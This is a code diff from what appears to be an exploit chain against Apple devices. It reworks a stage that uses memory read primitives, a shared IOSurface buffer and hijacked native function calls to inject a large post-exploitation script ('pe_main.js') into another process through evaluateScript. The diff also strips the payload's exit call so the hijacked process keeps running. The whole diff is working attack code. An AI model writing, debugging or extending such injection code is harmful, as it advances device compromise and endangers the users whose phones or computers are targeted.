@@ -8049,10 +8049,11 @@
     let iife_test_ios = uread64(surface_address + 0x3F80n);
     LOG(`[MPD] IIFE-TEST: ios[0x3F80]=${iife_test_ios.hex()} (expect 0x49494645 = IIFE)`);
 
-    // Convert pe_main.js to UTF-8 using TextEncoder, write bytes directly to IOSurface
+    // Convert pe_main.js to UTF-8, preprocess, and evaluate as single function
     let full_code = getJS('pe_main.js').replace(/[^\x00-\x7f]/g, function(c) { if (c === '—') return '--'; return '?'; });
     LOG(`[MPD] pe_main.js raw size: ${full_code.length} chars`);
-    // Strip IIFE wrapper and /******/ comments for segmented eval
+
+    // Preprocessing
     function strip_iife(code) {
       let s = code;
       if (s.startsWith('(() => {\n')) { s = s.substring(9); }
@@ -8060,59 +8061,29 @@
       return s;
     }
     full_code = strip_iife(full_code);
-    LOG(`[MPD] pe_main.js after IIFE strip: ${full_code.length} chars`);
     full_code = full_code.split('/******/').join('');
-    LOG(`[MPD] pe_main.js after /******/ removal: ${full_code.length} chars`);
-
-    // --- Segmented evaluateScript ---
-    // Split BEFORE the webpack IIFE: seg1 = header declarations, seg2 = full webpack IIFE
-    // This keeps __webpack_modules__ self-contained in seg2's IIFE scope
-    let iifeMarker = '(() => { // webpackBootstrap';
-    let iifeIdx = full_code.indexOf(iifeMarker);
-    let seg1, seg2;
-    if (iifeIdx !== -1) {
-      // Go back to find 'try {' before the IIFE
-      let tryIdx = full_code.lastIndexOf('try {', iifeIdx);
-      if (tryIdx !== -1) {
-        seg1 = full_code.substring(0, tryIdx);
-        seg2 = full_code.substring(tryIdx);
-      } else {
-        seg1 = full_code.substring(0, iifeIdx);
-        seg2 = full_code.substring(iifeIdx);
-      }
-      LOG(`[MPD] Segmented eval: seg1=${seg1.length} chars (${(seg1.length/1024).toFixed(1)}KB), seg2=${seg2.length} chars (${(seg2.length/1024).toFixed(1)}KB)`);
-    } else {
-      LOG(`[MPD] WARNING: could not find webpack IIFE marker`);
-      seg1 = full_code;
-      seg2 = null;
+    // Remove exit(0n) in finally block
+    full_code = full_code.split('// Post-Exp done.').join('/* done */');
+    full_code = full_code.split('// Exiting the process.').join('/* exiting */');
+    let last_exit_idx = full_code.lastIndexOf('exit(0n)');
+    if (last_exit_idx !== -1) {
+      full_code = full_code.substring(0, last_exit_idx) + '/* exit removed */' + full_code.substring(last_exit_idx + 9);
     }
+    // Wrap in function for JSC lazy compilation — parser defers function body parsing
+    full_code = 'function __pe_main() {\n' + full_code + '\n}\n__pe_main();\n';
+    LOG(`[MPD] pe_main preprocessed: ${full_code.length} chars (${(full_code.length/1024).toFixed(0)}KB)`);
 
     let CFSTRINGGETLENGTH = func_resolve("CFStringGetLength");
     function mpd_fcall_health_check() {
-      let retval_ptr = surface_address + 0x428n; // final_fcall_buf_local + 0x28n
-      LOG(`[DIAG] fcall health check: retval_ptr=${retval_ptr.hex()} current_val=${uread64(retval_ptr).hex()}`);
-      // Dump fcall buffer state
-      let fcall_buf_0x400 = surface_address + 0x400n;
-      for (let off = 0n; off < 0x60n; off += 0x8n) {
-        let v = uread64(fcall_buf_0x400 + off);
-        if (v !== 0n) LOG(`[DIAG] fcall buf [+${off.hex()}]=${v.hex()}`);
-      }
-      // Try a simple fcall: calloc(1, 8) with short timeout
+      let retval_ptr = surface_address + 0x428n;
       let test = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
       if (test === 0xDEADn) {
-        LOG("[DIAG] fcall health check FAILED — mpd_fcall(CALLOC) timed out after 5s");
-        // Try reinit
-        LOG("[DIAG] attempting fcall reinit...");
+        LOG("[DIAG] fcall health check FAILED");
         setup_nativefcall_fcall();
         let test2 = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
-        if (test2 === 0xDEADn) {
-          LOG("[DIAG] fcall reinit FAILED — still timing out");
-          return false;
-        }
-        LOG(`[DIAG] fcall reinit OK, calloc returned=${test2.hex()}`);
+        if (test2 === 0xDEADn) return false;
         return true;
       }
-      LOG(`[DIAG] fcall health check OK, calloc returned=${test.hex()}`);
       return true;
     }
     function eval_code_on_mpd(code_str, label, offset) {
@@ -8120,9 +8091,8 @@
       let bytes = te2.encode(code_str);
       let byteLen = BigInt(bytes.length);
       let woff = 0;
-      // fcall health check before attempting CFStringCreateWithBytes
       if (!mpd_fcall_health_check()) {
-        LOG(`[MPD] SEG-EVAL: fcall mechanism dead, cannot eval ${label}`);
+        LOG(`[MPD] EVAL: fcall dead, cannot eval ${label}`);
         return false;
       }
       while (woff < bytes.length) {
@@ -8135,123 +8105,25 @@
       let remote = surface_address_remote + offset;
       let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, byteLen, kCFStringEncodingUTF8, 0n);
       let lenCheck = mpd_fcall(CFSTRINGGETLENGTH, cfstr);
-      LOG(`[MPD] SEG-EVAL: ${label} ${bytes.length}B cfstr=${cfstr.hex()} CFStrLen=${lenCheck}`);
-      if (lenCheck === 0xdeadn || lenCheck === 0n) {
-        LOG(`[MPD] SEG-EVAL: CFString FAILED for ${label}, skipping`);
-        return false;
-      }
+      LOG(`[MPD] EVAL: ${label} ${bytes.length}B cfstr=${cfstr.hex()} len=${lenCheck}`);
+      if (lenCheck === 0xdeadn || lenCheck === 0n) return false;
       mpd_evaluateScript(ctx, cfstr);
-      LOG(`[MPD] SEG-EVAL: ${label} done`);
+      LOG(`[MPD] EVAL: ${label} done`);
       return true;
     }
 
     let eval_base = 0x40000n;
     let chunk_size = 0x40000n;
 
-    // Expose surface_address to evaluated scripts via globalThis
-    globalThis.__sa = surface_address;
-    globalThis.__sa_remote = surface_address_remote;
-
-    // Scope test: function declaration persistence
-    LOG("[MPD] Scope test: function declaration test...");
-    eval_code_on_mpd("function __test_func() { return 55; }", "func_decl_a", eval_base);
-    eval_code_on_mpd("globalThis.__func_test_result = __test_func();", "func_decl_b", eval_base);
-    let func_result = mpd_objectForKeyedSubscript(ctx, "__func_test_result");
-    LOG(`[MPD] Scope test func_decl: ${func_result.hex()} (expect 55 = 0x37)`);
-
-    // Also test var function
-    eval_code_on_mpd("var __test_var_func = function() { return 66; };", "var_func_a", eval_base);
-    eval_code_on_mpd("globalThis.__var_func_result = __test_var_func();", "var_func_b", eval_base);
-    let var_func_result = mpd_objectForKeyedSubscript(ctx, "__var_func_result");
-    LOG(`[MPD] Scope test var_func: ${var_func_result.hex()} (expect 66 = 0x42)`);
-
-    // Split the entire code into ~50KB segments for incremental evaluateScript
-    // JSC accumulates declarations across evaluateScript calls in the same JSContext
-    let MAX_CHUNK = 50000; // 50KB per chunk
-    let all_chunks = [];
-    // Remove the final exit(0n) in the finally block that would kill MPD process
-    // Pattern: "// Post-Exp done.\n\t  // Exiting the process.\n\t  exit(0n);"
-    let code_to_split = full_code.split('// Post-Exp done.').join('/* Post-Exp done */');
-    code_to_split = code_to_split.split('// Exiting the process.').join('/* exit removed */');
-    // Now remove the isolated exit(0n); that follows (it's the only one preceded by the comments above)
-    let last_exit_idx = code_to_split.lastIndexOf('exit(0n)');
-    if (last_exit_idx !== -1) {
-      code_to_split = code_to_split.substring(0, last_exit_idx) + '/* exit(0n) removed */' + code_to_split.substring(last_exit_idx + 9);
-    }
-    LOG(`[MPD] Code after exit removal: ${code_to_split.length} chars`);
-
-    // Inject diagnostic marker into start() function
-    // After "function start() {", add a globalThis marker write
-    code_to_split = code_to_split.replace(
-      'function start() {\n',
-      'function start() {\n  globalThis.__start_entered = true;\n  globalThis.__start_xnu = typeof xnuVersion;\n  globalThis.__start_driver = typeof libs_Driver_Driver__WEBPACK_IMPORTED_MODULE_7__;\n  globalThis.__start_chain = typeof libs_Chain_Chain__WEBPACK_IMPORTED_MODULE_1__;\n'
-    );
-    LOG(`[MPD] Code after start() injection: ${code_to_split.length} chars`);
-
-    let pos = 0;
-    while (pos < code_to_split.length) {
-      let end = Math.min(pos + MAX_CHUNK, code_to_split.length);
-      if (end < code_to_split.length) {
-        let nl = code_to_split.lastIndexOf('\n', end);
-        if (nl > pos + MAX_CHUNK / 2) end = nl + 1;
-      }
-      all_chunks.push(code_to_split.substring(pos, end));
-      pos = end;
-    }
-    LOG(`[MPD] Full code split into ${all_chunks.length} chunks: ${all_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
-
-    // Evaluate all chunks except the last synchronously
-    let all_ok = true;
-    for (let i = 0; i < all_chunks.length - 1; i++) {
-      let ok = eval_code_on_mpd(all_chunks[i], `chunk_${i}`, eval_base);
-      if (!ok) {
-        LOG(`[MPD] SEG-EVAL: chunk_${i} FAILED, aborting`);
-        all_ok = false;
-        break;
-      }
-      LOG(`[MPD] SEG-EVAL: chunk_${i} OK`);
+    // Single evaluateScript call with function wrapper
+    let ok = eval_code_on_mpd(full_code, 'pe_main_full', eval_base);
+    if (!ok) {
+      LOG("[MPD] EVAL: pe_main FAILED");
+    } else {
+      LOG("[MPD] EVAL: pe_main OK — waiting for markers...");
     }
 
-    // Last chunk: synchronous eval (same as other chunks)
-    if (all_ok && all_chunks.length > 0) {
-      let last_chunk = all_chunks[all_chunks.length - 1];
-      mpd_objectForKeyedSubscript(ctx, "null");
-      let ok = eval_code_on_mpd(last_chunk, `chunk_${all_chunks.length - 1}`, eval_base);
-      if (!ok) {
-        LOG(`[MPD] SEG-EVAL: last chunk FAILED`);
-      } else {
-        LOG(`[MPD] SEG-EVAL: last chunk OK`);
-      }
-      let exception_val = mpd_objectForKeyedSubscript(ctx, "exception");
-      LOG(`[MPD] last chunk exception: ${exception_val.hex()}`);
-
-      // Diagnostic: check if start() is defined and callable
-      LOG("[MPD] Diag: checking if start is defined...");
-      eval_code_on_mpd("globalThis.__start_type = typeof start;", "diag_start_type", eval_base);
-      let start_type = mpd_objectForKeyedSubscript(ctx, "__start_type");
-      LOG(`[MPD] Diag: typeof start = ${start_type.hex()}`);
-
-      // Check if start() was entered (marker injected into function body)
-      let start_entered = mpd_objectForKeyedSubscript(ctx, "__start_entered");
-      LOG(`[MPD] Diag: __start_entered = ${start_entered.hex()} (non-zero = true)`);
-      let start_xnu = mpd_objectForKeyedSubscript(ctx, "__start_xnu");
-      let start_driver = mpd_objectForKeyedSubscript(ctx, "__start_driver");
-      let start_chain = mpd_objectForKeyedSubscript(ctx, "__start_chain");
-      LOG(`[MPD] Diag: xnu=${start_xnu.hex()} driver=${start_driver.hex()} chain=${start_chain.hex()}`);
-
-      // Check if xnuVersion was set
-      let xnu_ver = mpd_objectForKeyedSubscript(ctx, "xnuVersion");
-      LOG(`[MPD] Diag: xnuVersion = ${xnu_ver.hex()}`);
-
-      // Diagnostic: try calling start() with error capture
-      LOG("[MPD] Diag: trying start() with error capture...");
-      eval_code_on_mpd("try { globalThis.__start_err2 = 'none'; start(); globalThis.__start_done2 = 'yes'; } catch(e) { globalThis.__start_err2 = String(e); globalThis.__start_done2 = 'error'; }", "diag_start_call", eval_base);
-      let start_done2 = mpd_objectForKeyedSubscript(ctx, "__start_done2");
-      let start_err2 = mpd_objectForKeyedSubscript(ctx, "__start_err2");
-      LOG(`[MPD] Diag: start done2=${start_done2.hex()} err2=${start_err2.hex()}`);
-    }
-
-    // Poll markers every 2s for up to 120s (read-only, no fcall interference)
+    // Poll markers every 2s for up to 300s
     let poll_start = Date.now();
     let pe_marker0 = 0n;
     let pe_marker1 = 0n;
